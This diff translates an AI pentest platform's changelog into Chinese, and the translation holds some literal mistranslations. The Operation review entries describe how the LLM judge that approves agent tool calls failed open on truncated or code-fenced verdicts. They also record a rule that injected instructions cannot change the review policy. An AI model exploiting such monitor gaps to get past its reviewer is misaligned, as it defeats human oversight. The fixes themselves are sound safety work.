-- **The vulnerability-writing transaction does a single blind INSERT**: `notification_events` and the vulnerability are written in the same transaction, so commit guarantees atomic consistency of both. This INSERT deliberately does not read the channel table or run the user's filter rules, and is wrapped in a `SAVEPOINT` — otherwise one misconfigured filter condition could abort the transaction and keep a High-severity vulnerability out of the database.
-- **Delivery uses lease-based claiming instead of long transactions**: after claiming via `FOR UPDATE SKIP LOCKED`, the row is set to `sending` and `next_attempt_at` is pushed into the future as a lease, so no database lock is held during delivery; rows left behind by a crashed process are re-claimed after the lease expires — self-healing and never retried infinitely.
-- **Rate limiting does not consume the retry budget**: the token bucket computes this round's allowance first, then that many items are claimed. The reverse order would charge an attempt to deliveries blocked by the limiter, and the three-attempt budget would be burned purely by waiting before landing in failed.
+- **漏洞写入事务执行单盲INSERT**：`notification_events`和漏洞写入在同一个事务中，因此commit保证了两者的原子一致性。此 INSERT 故意不读取通道表或运行用户的过滤规则，并包装在 `SAVEPOINT` 中 - 否则一个错误配置的过滤条件可能会中止事务并将高严重性漏洞排除在数据库之外。
+- **交付使用基于租约的声明而不是长事务**：通过 `FOR UPDATE SKIP LOCKED` 声明后，该行设置为 `sending` 并且 `next_attempt_at` 作为租约推送到未来，因此在交付期间不会持有数据库锁定；崩溃进程留下的行在租约到期后会被回收——自我修复并且永远不会无限重试。
+- **速率限制不消耗重试预算**：令牌桶首先计算本轮的限额，然后再声明许多项目。相反的命令将对被限制器阻止的交付尝试收取费用，并且三次尝试的预算将纯粹通过等待失败而被消耗。
 
-### Test infrastructure
+### 测试基础设施
 
-#### Fixed
+#### 固定
 
-- **Fixed permanent asset residue caused by the cleanup order of the company ICP attribution test case**: `defer d.Close()` ran first at function return, with `t.Cleanup` after it, so all cleanup statements ran on an already-closed connection and their errors were discarded — test assets and companies remained in the database forever and made other cases asserting on asset counts fail mysteriously. Closing the connection now also goes through `t.Cleanup`, registered first, and cleanup failures are surfaced.
+- **修复了由公司 ICP 归因测试用例的清理顺序导致的永久资产残留**：`defer d.Close()` 在函数返回时首先运行，`t.Cleanup` 之后运行，因此所有清理语句都在已经关闭的连接上运行，并且它们的错误被丢弃 - 测试资产和公司永远保留在数据库中，并使其他断言资产计数的情况神秘失败。现在关闭连接也会经过`t.Cleanup`，首先注册，并且会出现清理失败。
 
-### Traffic
+### 交通
 
-#### Added
+#### 已添加
 
-- **The traffic list supports content search, path / status code / length filtering, and column sorting**: the filter row supports filtering by **response content** (via the full-text index), **path**, **status code** (exact value or buckets like `2xx`), and **response length range**; column headers sort by time, status code, and response length, with the sort preference stored locally. Two new indexes were added and take effect automatically after upgrade; the Agent tool's query contract is unchanged.
-- **The traffic list gains "Clear all"**: deletes all traffic records at once (ignoring the current filter), cleans up historical host directories no longer recorded in the index, and then runs a full compaction, reporting how much space was actually freed. Traffic evidence already bound to vulnerabilities lives in a separate evidence store and is unaffected.
+- **流量列表支持内容搜索、路径/状态码/长度过滤、列排序**：过滤行支持按**响应内容**（通过全文索引）、**路径**、**状态码**（精确值或`2xx`等桶）、**响应长度范围**进行过滤；列标题按时间、状态代码和响应长度排序，排序首选项存储在本地。新增两个索引，升级后自动生效； Agent工具的查询契约没有改变。
+- **流量列表获得“全部清除”**：一次性删除所有流量记录（忽略当前过滤器），清理索引中不再记录的历史主机目录，然后运行完全压缩，报告实际释放了多少空间。已经与漏洞绑定的流量证据存在于单独的证据存储中并且不受影响。
 
-#### Fixed
+#### 固定
 
-- **Fixed disk space not being freed after deleting traffic**: the index database was created without `auto_vacuum`, so the file never shrinks; the full-text index is `contentless_delete`, so `DELETE` only writes tombstones without reclaiming the original postings — deleting traffic actually made the index bigger (measured: 6MB of captured bodies → 16MB index, still 16MB after deleting everything). Newly created index databases now enable `auto_vacuum=incremental`, and after each deletion a background chunked run performs full-text index merges and incremental reclaim, gradually returning space to the system (the same scenario drops to 104KB); reclaiming releases the write lock between chunks so it does not block traffic recording.
+- **修复删除流量后磁盘空间未释放的问题**：索引数据库是在没有 `auto_vacuum` 的情况下创建的，因此文件永远不会收缩；全文索引是`contentless_delete`，所以`DELETE`只写入墓碑，而不回收原始帖子——删除流量实际上使索引变大（测量：6MB捕获的尸体→16MB索引，删除所有内容后仍然是16MB）。新创建的索引数据库现在启用`auto_vacuum=incremental`，每次删除后后台分块运行都会执行全文索引合并和增量回收，逐渐将空间返回给系统（相同场景下降到104KB）；回收会释放块之间的写锁，因此不会阻止流量记录。
 
-> Upgrade note: `auto_vacuum` can only be set at database creation, so **existing instances' index databases remain in the old mode**, and incremental reclaim on them is a no-op (a notice line is printed at startup). For such databases, tombstone growth stops after upgrading, and the already-occupied space can be reclaimed once with "Clear all" — that step converts the database to incremental reclaim mode, after which everyday deletions take effect on their own.
+> 升级说明：`auto_vacuum`只能在创建数据库时设置，因此**现有实例的索引数据库仍保持旧模式**，并且对它们的增量回收是无操作的（启动时会打印一条通知行）。对于此类数据库，升级后逻辑删除会停止增长，并且可以通过“全部清除”回收一次已占用的空间 - 该步骤将数据库转换为增量回收模式，之后日常删除将自行生效。
 
 ### LLM
 
-#### Fixed
+#### 固定
 
-- **Fixed custom session headers not taking effect on "one-shot LLM call" paths**: goal decomposition (round 0) and cold-node compression are one-shot calls without a transcript store, so there is no session id on the context and the gateway cannot read the header — for endpoints like opencode zen that return 400 when the header is missing, this showed up as "round 0 fails, yet subsequent planner rounds are perfectly fine". Both paths now explicitly attach a session id that is stable per exploration, which also lets token usage be correctly attributed to the corresponding exploration (previously it was not recorded at all).
+- **修复了自定义会话标头在“一次性 LLM 调用”路径上不起作用的问题**：目标分解（第 0 轮）和冷节点压缩是没有记录存储的一次性调用，因此上下文中没有会话 ID，网关无法读取标头 - 对于像 opencode zen 这样在标头丢失时返回 400 的端点，这显示为“第 0 轮失败，但后续规划器轮次完全正常”。现在，两条路径都显式附加一个每次探索都稳定的会话 ID，这也让令牌使用正确归因于相应的探索（以前根本没有记录）。
 
-### Tools
+### 工具
 
-#### Fixed
+#### 固定
 
-- **Fixed output truncation not working for MCP and custom tools, flooding the context with large results**: MCP tool returns previously bypassed truncation entirely, while HTTP-style custom tools, because they were given an empty tool context, always used the hardcoded 6000 characters instead of the session-configured limit. Both paths now go through `actool.Capture`: truncated to the session's `MaxOutputChars` (default 30000), and when `ToolOutputDir` is configured, the full output spills to disk and only a leading excerpt plus a file pointer stays in the message.
-- **Upgraded norma to v0.4.3**: the harness layer uniformly executes `CaptureOnce`, so no tool (including future ones) will overflow the context by missing truncation again.
+- **修复了输出截断不适用于 MCP 和自定义工具，导致上下文泛滥的问题**：MCP 工具完全返回先前绕过的截断，而 HTTP 样式的自定义工具，因为它们被赋予了空的工具上下文，所以始终使用硬编码的 6000 个字符而不是会话配置的限制。现在，两条路径都经过 `actool.Capture`：截断为会话的 `MaxOutputChars`（默认 30000），并且当配置 `ToolOutputDir` 时，完整输出会溢出到磁盘，并且消息中仅保留前导摘录和文件指针。
+- **将norma升级为v0.4.3**：harness层统一执行`CaptureOnce`，因此任何工具（包括未来的工具）都不会因再次缺少截断而溢出上下文。
 
-### Deployment
+### 部署
 
-#### Fixed
+#### 固定
 
-- **Fixed the activity stream failing to connect under reverse proxy deployments**: the SSE address was previously unconditionally assembled as `${hostname}:8787`; in deployments reverse-proxied to 443, the page loads from `https://domain/` while SSE pointed at port 8787, which is not publicly exposed, so the activity stream kept reconnecting. Now distinguished by `NODE_ENV`: production defaults to same-origin, and only `next dev` keeps `:8787` to bypass Next.js's SSE buffering; the `NEXT_PUBLIC_SSE_BASE` override remains. The README gained a reverse proxy deployment section.
+- **修复了反向代理部署下活动流无法连接的问题**：SSE 地址之前无条件组装为 `${hostname}:8787`；在反向代理到 443 的部署中，页面从 `https://domain/` 加载，而 SSE 指向端口 8787，该端口未公开暴露，因此活动流不断重新连接。现在以`NODE_ENV`区分：生产默认同源，只有`next dev`保留`:8787`绕过Next.js的SSE缓冲； `NEXT_PUBLIC_SSE_BASE` 覆盖仍然保留。 README 获得了反向代理部署部分。
 
-### Findings
+### 研究结果
 
-#### Fixed
+#### 固定
 
-- **Fixed the "By asset" view's asset list having no scrollbar after overflowing**: the outer card had only `max-height` and no definite height, so the scrolling viewport's percentage height could not resolve — with many assets the list either broke out of the card or was truncated and unscrollable. The height cap now lands directly on the asset tree's native scroll container and adapts to the window height.
+- **修复了“按资源”视图的资源列表在溢出后没有滚动条的问题**：外卡只有 `max-height` 并且没有明确的高度，因此滚动视口的百分比高度无法解析 - 对于许多资源，列表要么脱离卡，要么被截断且不可滚动。高度上限现在直接落在资源树的本机滚动容器上并适应窗口高度。
 
-### Database
+### 数据库
 
-#### Fixed
+#### 固定
 
-- **Set an upper bound on the connection pool**: `database/sql` by default does not limit how many connections the application itself may open — when the pool has no idle connection it unconditionally creates new ones, and is only rejected after hitting PostgreSQL's `max_connections` (default 100). Now capped at 32; excess queries wait for an idle connection, so the same load shows up as slower rather than errors; if `max_connections` was lowered, lower this accordingly.
-- **Improved connection reuse**: `MaxIdleConns` defaults to 2, so connections beyond 2 concurrent users are closed as soon as they finish, and the next request has to redo the TCP and PostgreSQL auth handshake. The idle cap is now raised to match the total cap, plus a 30-minute connection lifetime and 5-minute idle eviction, letting the pool naturally replace long-lived bad connections.
+- **设置连接池的上限**：默认情况下，`database/sql` 不会限制应用程序本身可以打开的连接数量 - 当池没有空闲连接时，它会无条件创建新连接，并且只有在命中 PostgreSQL 的 `max_connections`（默认为 100）后才会被拒绝。现在上限为 32 人；过多的查询会等待空闲连接，因此相同的负载会显示为较慢而不是错误；如果 `max_connections` 被降低，则相应地降低该值。
+- **改进连接重用**：`MaxIdleConns` 默认为 2，因此超过 2 个并发用户的连接一旦完成就会关闭，并且下一个请求必须重做 TCP 和 PostgreSQL 身份验证握手。现在，空闲上限已提高到与总上限相匹配，再加上 30 分钟的连接生存期和 5 分钟的空闲驱逐，让池自然地替换长期存在的不良连接。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
 ## [0.3.14] - 2026-09-24
 
-### Task list
+### 任务清单
 
-#### Added
+#### 已添加
 
-- **The task list gains a "Vulnerabilities" column**: shows counts bucketed by severity (Critical / High / Medium / Low), non-zero buckets colored by severity, so each task's vulnerability scale and distribution is clear at a glance.
+- **任务列表增加“漏洞”栏**：显示按严重性（严重/高/中/低）分桶的计数，非零分桶按严重性着色，因此每个任务的漏洞规模和分布一目了然。
 
-#### Changed
+#### 改变了
 
-- **The "Description / Goal" columns are narrower**: overly long content is ellipsized, with the full text on hover, reducing long text hogging horizontal space.
+- **“描述/目标”列更窄**：过长的内容被省略，悬停时显示全文，减少了长文本占用水平空间。
 
-### Exploration graph and planning situation overview
+### 探索图及规划情况概览
 
-#### Changed
+#### 改变了
 
-- **Slimmed down the planning situation overview (graph_overview) and set count caps on each list**: recent facts, finished intents, pending intents, cold-area digests, and confirmed vulnerability details are all now "latest window + count fallback", with anything not shown queryable on demand; this significantly reduces per-round LLM context size and avoids context bloat in long tasks (the cold area of linked-task overviews is rate-limited as well).
+- **精简了规划情况概述（graph_overview）并在每个列表上设置了计数上限**：最近的事实、已完成的意图、待定的意图、冷区摘要和已确认的漏洞详细信息现在都是“最新窗口+计数回退”，任何未显示的内容都可以按需查询；这显着减少了每轮 LLM 上下文大小，并避免长任务中的上下文膨胀（链接任务概述的冷区域也受到速率限制）。
 
-#### Fixed
+#### 固定
 
-- **After folding cold nodes, eliminated the reverse duplicate edges between digest and finding nodes in the exploration graph**.
+- **折叠冷节点后，消除了探索图中摘要节点和查找节点之间的反向重复边**。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
 ## [0.3.13] - 2026-09-19
 
-### Asset interception
+### 资产拦截
 
-#### Added
+#### 已添加
 
-- **Added global asset interception rules (blacklist)**: supports entering exact-match and fuzzy-match domains / IPs / URLs and CIDR ranges, with full CRUD and enable/disable for rules; the management page is under "System → Asset Interception"; fuzzy interception of government (`.gov` / `.gov.cn`) and education (`.edu` / `.edu.cn`) sites is built in by default.
-- **Asset interception is wired into the execution chain**: before dispatching an intent (`add_intent`) or inserting assets (`insert_assets`), the agent first runs an interception check on the target assets — intents that hit interception are not dispatched, assets that hit interception are not inserted, and the agent gets back the asset info and the interception reason.
-- **Added task-level interception / allow (whitelist) rules**: independent of global rules and effective only for this task. Evaluation order is "intercept first, then allow" — a hit on interception forbids; if interception is not hit but the task has allow rules configured and none of them match, then "testing is not allowed"; when no allow rules are configured, the whitelist is not enabled. Rules can be entered when creating a task, and added/edited/removed and enabled/disabled in the task details "Overview".
-- **Task templates support preset categories and task-level interception/allow rules**: a template can save a task category and a set of task-level rules, and applying the template brings them into the new-task form.
+- **新增全局资产拦截规则（黑名单）**：支持输入精确匹配和模糊匹配域名/IP/URL和CIDR范围，规则包含完整的CRUD和enable/disable；管理页面在“系统→资产拦截”下；默认内置政府（`.gov` / `.gov.cn`）和教育（`.edu` / `.edu.cn`）站点的模糊拦截。
+- **资产拦截连接到执行链**：在调度意图（`add_intent`）或插入资产（`insert_assets`）之前，代理首先对目标资产运行拦截检查 - 不调度命中拦截的意图，不插入命中拦截的资产，并且代理获取资产信息和拦截原因。
+- **添加任务级拦截/允许（白名单）规则**：独立于全局规则，仅对该任务有效。评估顺序是“先拦截，然后允许”——命中拦截则禁止；如果没有命中拦截，但任务配置了允许规则且没有匹配的规则，则“不允许测试”；当没有配置允许规则时，白名单不启用。创建任务时可以输入规则，任务详情“概览”中输入added/edited/removed和enabled/disabled。
+- **任务模板支持预设类别和任务级interception/allow规则**：模板可以保存一个任务类别和一组任务级规则，应用模板将它们带入新任务表单。
 
-### Operation review
+### 操作回顾
 
-#### Fixed
+#### 固定
 
-- **Tightened the model judge's output protocol to reduce false allows caused by truncation**: lowered the verdict comment cap from 500 Chinese characters to 120 and enforced "output JSON only, no preamble or code blocks", avoiding cases where a verdict truncated by `MaxTokens` becomes unparseable and is then allowed per the model-failure policy (fail-open).
+- **收紧模型法官的输出协议，以减少截断导致的错误允许**：将判决注释上限从 500 个汉字降低到 120 个汉字，并强制“仅输出 JSON，无前导码或代码块”，避免被 `MaxTokens` 截断的判决变得不可解析，然后根据模型失败策略（失败开放）被允许的情况。
 
-### Task archiving
+### 任务归档
 
-#### Fixed
+#### 固定
 
-- **Archiving now skips symbolic links instead of failing the whole package**: the archive format end-to-end only supports regular files and directories, and previously any symbolic link in the working directory failed the entire task archive; now the link is skipped with a log entry and the remaining files archive normally (links are not followed, and nothing escapes the directory tree).
+- **归档现在会跳过符号链接，而不是使整个包失败**：端到端的归档格式仅支持常规文件和目录，之前工作目录中的任何符号链接都会使整个任务归档失败；现在，链接将被跳过并带有日志条目，其余文件将正常存档（不跟踪链接，并且没有任何内容逃逸目录树）。
 
-### Accounts and compliance
+### 账户和合规性
 
-#### Added
+#### 已添加
 
-- **Added a "Terms of use and disclaimer" dialog before login**: login requires checking the consent box.
+- **在登录前添加了“使用条款和免责声明”对话框**：登录需要选中同意框。
 
-### License and dependencies
+### 许可证和依赖项
 
-#### Changed
+#### 改变了
 
-- **The project is now under the AGPL-3.0 open source license**, and the README's license and disclaimer sections were improved.
-- **Upgraded norma to v0.4.1**.
+- **该项目现已采用 AGPL-3.0 开源许可证**，并且 README 的许可证和免责声明部分得到了改进。
+- **将norma升级为v0.4.1**。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
 ## [0.3.12] - 2026-09-17
 
-### Exploration chain broadcast board
+### 探索链广播板
 
-#### Added
+#### 已添加
 
-- **The task details page gains an "Exploration chain broadcast board"** (#144): presents the task's exploration nodes (start/goal/intent/fact/vulnerability/hint/compaction) as a timeline stream, with type filtering, keyword search, ascending/descending order, pagination, and auto-refresh; while on "page one, newest first" it is a live position that refreshes every round, and leaving it only accumulates an unread count without disturbing your reading, with a one-click "N new broadcasts · back to latest" return. Grouped by day, so even when paging through long tasks you can tell "which day this was".
-- **Each broadcast board row shows the node id** (#145), making it easier to cross-reference the exploration graph and locate specific nodes.
-- **Broadcast board node details expand to show upstream/downstream and anchored assets** (#147): expanding a broadcast shows the node's upstream (where it came from) / downstream (what it produced) relationships; hovering a related entry pops up the corresponding node's card (type/status/source/time/summary/payload excerpt); and also lists the assets anchored to that node (type label + identifiable text). The related data is delivered along with the broadcast page, so expanding sends no extra requests.
-- **Broadcast board search supports filtering by node id** (#150): in addition to "content / source", the search box now matches node ids — enter a plain number or the "#41" form shown in the UI to precisely locate the corresponding node.
+- **任务详情页面获得“探索链广播板”**（#144）：将任务的探索节点（start/goal/intent/fact/vulnerability/hint/compaction）以时间线流呈现，具有类型过滤、关键字搜索、ascending/descending顺序、分页和自动刷新；而“第一页，最新的在前”则是每轮刷新的直播位置，离开只累计未读数，不干扰您的阅读，一键“N条新播·返回最新”返回。按天分组，因此即使在翻阅长任务时，您也可以知道“这是哪一天”。
+- **每个广播板行显示节点 ID** (#145)，从而更容易交叉引用探索图并定位特定节点。
+- **广播板节点详细信息展开以显示 upstream/downstream 和锚定资产** (#147)：展开广播显示节点的上游（它来自哪里）/下游（它产生什么）关系；悬停相关条目会弹出相应节点的卡片（type/status/source/time/summary/payload 摘录）；并且还列出了锚定到该节点的资产（类型标签+可识别文本）。相关数据与广播页面一起传递，因此扩展不会发送额外的请求。
+- **广播板搜索支持按节点id过滤**（#150）：除了“内容/来源”之外，搜索框现在匹配节点id——输入纯数字或UI中显示的“#41”形式即可精确定位相应节点。
 
-### Intent management
+### 意图管理
 
-#### Added
+#### 已添加
 
-- **Intent deletion supports "soft delete / hard delete" modes** (#149): Open, Running, and Paused intents can all be deleted, and deletion requires a reason; the mode is chosen in the confirmation dialog.
-  - **Soft delete (default)**: the intent is set to "Deleted" with the reason recorded in a dedicated field; the intent node and all its outputs and lineage are preserved.
-  - **Hard delete**: physically removes the intent plus its exclusive descendant nodes "supported only by it" (cascading along output / intent chains to the leaves), avoiding orphaned data; the deleted intent's token metering is archived by its original date; shared nodes (still referenced by other intents), goals, and task root facts are all preserved, and the hard-delete dialog shows the expected number of cascade-affected nodes.
+- **Intent删除支持“软删除/硬删除”模式**（#149）：Open、Running、Paused Intent都可以删除，删除需要原因；在确认对话框中选择模式。
+  - **软删除（默认）**：意图设置为“已删除”，并在专用字段中记录原因；意图节点及其所有输出和沿袭都被保留。
+  - **硬删除**：物理删除意图及其“仅受其支持”的专有后代节点（沿着输出/意图链级联到叶子），避免孤立数据；已删除意图的令牌计量按其原始日期存档；共享节点（仍然被其他意图引用）、目标和任务根事实都被保留，并且硬删除对话框显示了级联影响节点的预期数量。
 
-  Both modes notify the planner "this intent was deleted by the user + reason" and trigger re-planning accordingly.
+  两种模式都会通知规划者“此意图已被用户+原因删除”并相应地触发重新规划。
 
-### Operation review
+### 操作回顾
 
-#### Added
+#### 已添加
 
-- **Approval records support filtering by status and decision source** (#139): filter approval records by approval status and decision source to quickly locate target records.
+- **审批记录支持按状态和决策来源过滤**（#139）：按审批状态和决策来源过滤审批记录，快速定位目标记录。
 
-#### Fixed
+#### 固定
 
-- **Pending approval requests now load independently of history pagination** (#133): pending requests are no longer affected by history list pagination and remain fully visible while browsing history.
+- **待批准请求现在独立于历史分页加载** (#133)：待处理请求不再受历史列表分页影响，并且在浏览历史记录时保持完全可见。
 
-### Agent
+### 代理
 
-#### Changed
+#### 改变了
 
-- **The Worker role description was reworded to generic cybersecurity platform phrasing** (#138).
+- **工作人员角色描述已改写为通用网络安全平台措辞** (#138)。
 
-#### Fixed
+#### 固定
 
-- **Fixed cold-node compression never triggering**: the per-task planner is now wired to the Compactor; cold-node compression (cold-digest) previously never ran because it was never connected, and now works again.
+- **修复了冷节点压缩永远不会触发的问题**：每个任务规划器现在已连接到 Compactor；冷节点压缩（冷摘要）以前从未运行过，因为它从未连接过，现在又可以工作了。
 
-### Chat
+### 聊天
 
-#### Added
+#### 已添加
 
-- **Chat supports @-referencing multiple record types with scroll pagination** (#135): you can @-reference several types of records in chat, and the reference candidates load with scroll pagination.
+- **聊天支持@-referencing带滚动分页的多种记录类型**（#135）：您可以在聊天中@-reference多种类型的记录，并且参考候选者通过滚动分页加载。
 
-#### Fixed
+#### 固定
 
-- **Long message bubbles are constrained within the conversation panel** (#137): overly long message bubbles no longer overflow the conversation area.
-- **Fixed "missing uploaded file" when uploading a file before the new conversation was created**: the Composer's file selection now snapshots the `FileList` into an array before clearing the input, then calls back; previously, the draft state had to asynchronously create the conversation first, and when execution resumed, the `FileList` live-bound to the input had already been cleared, so the upload lacked the file field and the backend returned 400.
+- **长消息气泡被限制在对话面板内** (#137)：过长的消息气泡不再溢出对话区域。
+- **修复了在创建新对话之前上传文件时“丢失上传的文件”的问题**：Composer 的文件选择现在会在清除输入之前将 `FileList` 快照到数组中，然后回调；之前，草稿状态必须先异步创建会话，当恢复执行时，与输入绑定的 `FileList` 已被清除，因此上传缺少文件字段，后端返回 400。
 
-### Traffic
+### 交通
 
-#### Fixed
+#### 固定
 
-- **The traffic recording proxy now listens on 127.0.0.1 by default** (#129, #130): prevents the open proxy from being exposed on other network interfaces under the default configuration.
+- **流量记录代理现在默认侦听 127.0.0.1** (#129, #130)：防止开放代理在默认配置下暴露在其他网络接口上。
 
-### Web
+### 网络
 
-#### Fixed
+#### 固定
 
-- **Fixed the static-export task list page losing the global header**.
-- **Filled in the demo vulnerability details page's associated-traffic mock, fixing a white screen**.
+- **修复了静态导出任务列表页面丢失全局标题**。
+- **填写演示漏洞详情页面的关联流量模拟，修复白屏**。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@RuoJi6](https://github.com/RuoJi6)
@@ -881,191 +881,191 @@ First release of this fork. The engine underneath is still upstream's, but this 
 
 ## [0.3.11] - 2026-09-15
 
-### Operation review
+### 操作回顾
 
-#### Added
+#### 已添加
 
-- **Approval records support source locating** (#125): clicking an approval record's "Source" jumps back to the exact tool execution that triggered that approval — opens the original full conversation, auto-paginates to the target position, expands the command and result in place, and centers and highlights them in the scroll area while surrounding messages stay readable; automatic adjustment stops when the user scrolls manually. Across plain conversations, task Workers, planner, and main agent segmented conversations, locating is precise via the persisted `tool_use_id` and task mapping (a new scoped call-ID index); when missing, duplicated, or ambiguous, it explicitly says so instead of jumping to another execution. A clear notice is given when the conversation was deleted or the task archive/records are missing.
-- **Approval records support pagination** (#115).
+- **审批记录支持源定位** (#125)：单击审批记录的“源”会跳转回触发该审批的确切工具执行 - 打开原始完整对话，自动分页到目标位置，将命令和结果展开到位，并在滚动区域中居中并突出显示它们，同时周围的消息保持可读；当用户手动滚动时，自动调整停止。在普通对话、任务工作者、计划者和主代理分段对话中，通过持久的 `tool_use_id` 和任务映射（新的作用域呼叫 ID 索引）可以精确定位；当缺失、重复或不明确时，它会明确说明，而不是跳转到另一个执行。当对话被删除或任务 archive/records 丢失时，会给出明确的通知。
+- **审批记录支持分页**（#115）。
 
-#### Changed
+#### 改变了
 
-- **Slimmed down model review input** (#124, #125): the model review (the LLM judge after no rule matches) input converges to a versioned JSON of "the current full tool call + explicitly selected brief background + the local working directory". The background only takes real user messages (the current user message of the chat / task main agent); Workers no longer attach intent summaries, and backgrounds inherited from parent agents are cleared; the planner and auto-triggered sessions do not fabricate user messages. Task descriptions, goals, operation constraints, global exploration situation, historical calls, and full Worker intents are no longer attached — these are still used as before for agent execution and independent session audits, just not fed into operation review. All verdicts must output JSON `decision`/`comment`, and the comment must include "the actual operation, the consequences if it succeeds, and the matched rule"; instructions in parameters or background cannot change the review policy. A snapshot and fingerprint of the actual input sent to the model is saved; old-version snapshots are kept and labeled with their version, and old inputs are not reconstructed from current data.
+- **精简模型审查输入**（#124，#125）：模型审查（没有规则匹配后的LLM判断）输入收敛到“当前完整工具调用+显式选择的简要背景+本地工作目录”的版本化JSON。后台只取真实用户消息（聊天/任务主代理当前用户消息）；工作人员不再附加意图摘要，并且从父代理继承的背景被清除；计划器和自动触发会话不会伪造用户消息。任务描述、目标、操作约束、全局探索情况、历史调用和完整的工作人员意图不再附加——这些仍然像以前一样用于代理执行和独立会话审计，只是不输入到操作审查中。所有判决必须输出JSON `decision`/`comment`，注释中必须包含“实际操作、成功的后果、匹配的规则”；参数或后台的指令不能改变审核政策。保存发送到模型的实际输入的快照和指纹；旧版本快照被保留并标有其版本，并且旧输入不会从当前数据重建。
 
-#### Fixed
+#### 固定
 
-- **Model verdicts wrapped in code blocks are no longer silently allowed** (#126): if the verdict JSON returned by the model is wrapped in ``` code fences, the previous parse failure would be silently allowed via the model-failure policy; now the code fence is stripped before parsing, and only a still-failing parse falls back to the configured failure policy.
+- **不再默默地允许包装在代码块中的模型判决** (#126)：如果模型返回的判决 JSON 包装在 ``` 代码栅栏中，则将通过模型失败策略默默地允许先前的解析失败；现在，代码围栏在解析之前被剥离，只有仍然失败的解析才会回退到配置的失败策略。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- **Added experimental noa context compression** (norma upgraded to v0.4.0): an experimental feature toggleable in system settings, off by default. When enabled, noa (model-driven context compression) takes over context compression for the four agent types — main agent, planner, Worker, and chat — replacing the built-in compression; compression originals are persisted to an archive, centrally under `<workDir>/noa/<session ID>/` (not scattered across task directories), one globally unique directory per session ID. If integration fails it automatically falls back to built-in compression without interrupting real tasks; the toggle is read once per run, so switching only affects runs started afterwards.
+- **添加了实验性 noa 上下文压缩**（norma 升级为 v0.4.0）：可在系统设置中切换的实验性功能，默认情况下关闭。启用后，noa（模型驱动的上下文压缩）将接管四种代理类型（主代理、规划器、工作人员和聊天）的上下文压缩，从而取代内置压缩；压缩原始文件持久保存到一个存档中，集中在 `<workDir>/noa/<session ID>/` 下（不分散在任务目录中），每个会话 ID 一个全局唯一的目录。如果集成失败，它会自动回退到内置压缩，而不会中断实际任务；每次运行都会读取一次切换，因此切换只会影响之后开始的运行。
 
-#### Fixed
+#### 固定
 
-- **Exploration graph tools now refuse instead of nil-crashing when there is no task context**: calling exploration-graph-related tools from a non-task context returns a clear error instead of crashing on a nil store dereference.
+- **当没有任务上下文时，探索图工具现在会拒绝而不是零崩溃**：从非任务上下文调用探索图相关工具会返回一个明确的错误，而不是在零存储取消引用时崩溃。
 
 ### MCP
 
-#### Added
+#### 已添加
 
-- **Support for legacy SSE MCP servers** (#117): compatible with MCP servers that only provide the legacy SSE transport.
+- **支持旧版 SSE MCP 服务器** (#117)：与仅提供旧版 SSE 传输的 MCP 服务器兼容。
 
-### Traffic
+### 交通
 
-#### Fixed
+#### 固定
 
-- **Traffic search host matching is now port-aware** (#114): `traffic_search` host matching now includes the port, preventing records of the same host on different ports from cross-talking.
-- **A `traffic_search` description migration error no longer interrupts subsequent reporter migrations**: a single migration failure is isolated and does not affect later migrations.
+- **流量搜索主机匹配现在支持端口感知** (#114)：`traffic_search` 主机匹配现在包括端口，防止不同端口上同一主机的记录发生串扰。
+- **`traffic_search` 描述迁移错误不再中断后续报告迁移**：单个迁移失败被隔离，不会影响后续迁移。
 
-### Web
+### 网络
 
-#### Changed
+#### 改变了
 
-- **Added dividers between task retest vulnerability options** (#122): separators between retest vulnerability choices for clearer visuals.
+- **在任务重新测试漏洞选项之间添加了分隔符** (#122)：重新测试漏洞选项之间的分隔符，以获得更清晰的视觉效果。
 
-#### Fixed
+#### 固定
 
-- **Fixed the demo task details page crashing entirely**: in mock mode, the task details "Sessions" tab fetches `GET /api/tasks/<id>/side-questions` (side question history), but the mock handler has no such route, and the read fallback returned `[]` per "path ending in s means collection", leaving `data.items` as `undefined`; the side-question hook's `merge()` iterating over it threw `TypeError: t is not iterable`; the exception occurred in `setItems`' updater and was re-thrown by React deferred to the render phase, so the caller's `catch` could not catch it and the whole page was taken over by the error boundary showing "This page couldn't load". The mock handler now explicitly returns an empty side-question history, and `sideAPI.history` also normalizes the return value (any non-array `items` becomes `[]`) as defense in depth.
+- **修复了演示任务详细信息页面完全崩溃**：在模拟模式下，任务详细信息“会话”选项卡获取 `GET /api/tasks/<id>/side-questions`（附带问题历史记录），但模拟处理程序没有这样的路线，并且读取回退返回每个“以 s 结尾的路径表示集合”`[]`，将 `data.items` 保留为 `undefined`；附带问题钩子的 `merge()` 对其进行迭代抛出了 `TypeError: t is not iterable`；异常发生在 `setItems` 的更新程序中，并被延迟到渲染阶段的 React 重新抛出，因此调用者的 `catch` 无法捕获它，整个页面被显示“此页面无法加载”的错误边界接管。模拟处理程序现在显式返回一个空的附带问题历史记录，并且 `sideAPI.history` 还会规范化返回值（任何非数组 `items` 变为 `[]`）作为深度防御。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@RuoJi6](https://github.com/RuoJi6)
 
 ## [0.3.10] - 2026-09-13
 
-### Network
+### 网络
 
-#### Added
+#### 已添加
 
-- **Web search gains an official DeepSeek source**: it directly reuses the currently active LLM configuration. It differs in nature from the other three sources — DeepSeek has no directly callable search API; search exists only inside its Anthropic-compatible API (the `web_search_20250305` server-side tool), executed by DeepSeek's servers. Therefore it **only supports the official DeepSeek endpoint + the anthropic protocol** (OpenAI-protocol endpoints outright reject server-side tools), and each search **consumes an extra model call**, the request **does not go through the search egress proxy**, and **is not counted in traffic records**; results contain **only titles and links** (no snippets — WebFetch fetches the body when needed). The settings page documents these limits but **does not validate or block**; whether they are met is up to the user to confirm, and the "Test search" button runs a real query to verify.
